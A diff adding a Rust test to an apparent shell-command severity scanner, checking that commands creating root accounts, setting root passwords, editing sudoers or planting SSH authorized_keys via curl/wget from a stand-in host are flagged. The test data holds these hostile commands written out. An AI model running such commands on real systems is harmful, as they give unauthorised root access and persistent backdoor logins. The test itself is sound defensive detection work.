@@ -113,3 +113,26 @@ fn what_follows_a_percent_in_a_cron_line_is_the_programs_input() {
     assert_eq!(cron("0 3 * * * root tar czf /var/backups/etc-$(date +\\%F).tgz /etc"), None);
     assert_eq!(cron("0 3 * * * root mail -s report root%all is well"), None);
 }
+
+#[test]
+fn more_ways_to_add_root_accounts_passwords_sudo_rules_and_keys_are_found() {
+    for cmd in [
+        "usermod -aGsudo anna",
+        "adduser --quiet anna sudo",
+        "echo 'x:x:0:0::/root:/bin/sh' >> /etc/passwd",
+        "echo 'root:x' | chpasswd",
+        "rsync x /etc/sudoers.d/y",
+    ] {
+        assert!(worst(cmd) >= Some(Severity::Medium), "{cmd}: {:?}", reasons(cmd));
+    }
+    assert_eq!(worst("echo 'x:x:0:0::/root:/bin/sh' >> /etc/passwd"), Some(Severity::Critical));
+    assert_eq!(worst("curl http://x/y -o /root/.ssh/authorized_keys"), Some(Severity::Critical));
+    assert_eq!(worst("wget -O /home/anna/.ssh/authorized_keys2 http://x/y"), Some(Severity::Critical));
+    // a copy of the keys taken elsewhere adds none
+    let cmd = "cat /root/.ssh/authorized_keys > /backup/authorized_keys";
+    assert!(worst(cmd) < Some(Severity::High), "{cmd}: {:?}", reasons(cmd));
+    // ordinary uses stay quiet
+    for cmd in ["usermod -aGvideo anna", "adduser --quiet anna video", "grep anna /etc/passwd >> /var/log/x"] {
+        assert!(worst(cmd) < Some(Severity::Medium), "{cmd}: {:?}", reasons(cmd));
+    }
+}
